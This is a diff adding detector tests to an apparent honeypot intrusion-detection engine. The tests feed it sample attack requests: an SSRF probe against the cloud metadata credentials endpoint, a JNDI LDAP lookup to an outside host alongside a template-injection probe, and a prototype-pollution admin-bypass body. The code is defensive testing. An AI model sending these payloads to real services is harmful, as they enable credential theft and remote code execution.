@@ -5,12 +5,14 @@ from engine.collectors.request_collector import build_context
 from engine.core.config import EngineConfig
 from engine.core.detection import AttackCategory
 from engine.core.engine import DetectionEngine
+from engine.core.factory import build_default_engine
 from engine.detectors.directory_enum import DirectoryEnumerationDetector
 from engine.events.event import SecurityEvent
 from engine.events.event_processor import EventProcessor
 from engine.events.storage_interface import EventSink
+from engine.network.connection_monitor import _scrub_probe_bytes
 from engine.network.port_scan_detector import PortScanDetector
-from engine.rules.mitre import get_mitre_info
+from engine.rules.mitre import get_mitre_info, get_mitre_info_for_detector
 from engine.server.request_handler import RequestHandler
 from engine.server.response_simulator import ResponseSimulator
 
@@ -89,3 +91,59 @@ def test_client_profiler_extracts_safe_hacker_details_without_passwords():
     assert "missing_host" in meta["header_anomalies"]
     assert "proxy_headers_present" in meta["header_anomalies"]
     assert len(meta["payload_sha256"]) == 16
+
+
+def test_advanced_detectors_ssrf_ssti_api_and_honeytoken():
+    eng = build_default_engine()
+    assert len(eng.detectors) == 12
+
+    ssrf_ctx = build_context(
+        source_ip="127.0.0.1",
+        method="GET",
+        target="/proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        headers={"host": "localhost", "user-agent": "curl/8.5"},
+        body=b"",
+    )
+    ssrf_hits = eng.analyze(ssrf_ctx)
+    assert any(r.detector == "ssrf_cloud_metadata" for r in ssrf_hits)
+    assert get_mitre_info_for_detector("ssrf_cloud_metadata", AttackCategory.SUSPICIOUS_REQUEST)["technique_id"] == "T1552.005"
+
+    ssti_ctx = build_context(
+        source_ip="127.0.0.1",
+        method="GET",
+        target="/render?q=${jndi:ldap://198.51.100.1/a}&name={{7*7}}",
+        headers={"host": "localhost", "user-agent": "tplmap/0.5"},
+        body=b"",
+    )
+    assert any(r.detector == "ssti_template_injection" for r in eng.analyze(ssti_ctx))
+
+    api_ctx = build_context(
+        source_ip="127.0.0.1",
+        method="POST",
+        target="/api/users/update",
+        headers={"host": "localhost", "user-agent": "python-requests/2.31", "x-original-url": "/admin"},
+        body=b'{"__proto__":{"is_admin":true}}',
+    )
+    assert any(r.detector == "api_auth_bypass" for r in eng.analyze(api_ctx))
+
+    canary_ctx = build_context(
+        source_ip="127.0.0.1",
+        method="POST",
+        target="/api/status?canary=AKIA_DECOY_HONEYGRID_0000",
+        headers={"host": "localhost", "user-agent": "curl/8.5"},
+        body=b"probe_id=HONEYTOKEN_DECOY_0000_DO_NOT_USE",
+    )
+    assert any(r.detector == "honeytoken_canary" for r in eng.analyze(canary_ctx))
+
+
+def test_decoy_canary_lures_and_tcp_probe_scrubbing():
+    sim = ResponseSimulator()
+    aws_resp = sim.build_response("GET", "/.aws/credentials")
+    assert aws_resp.status_code == 200
+    assert "AKIA_DECOY_HONEYGRID_0000" in aws_resp.body
+
+    banner, preview, proto = _scrub_probe_bytes(b"USER admin\r\nPASS supersecretpass\r\n")
+    assert proto == "tcp-payload"
+    assert "USER admin" in banner
+    assert "supersecretpass" not in preview
+    assert "[CREDENTIAL_LINE_REDACTED]" in preview
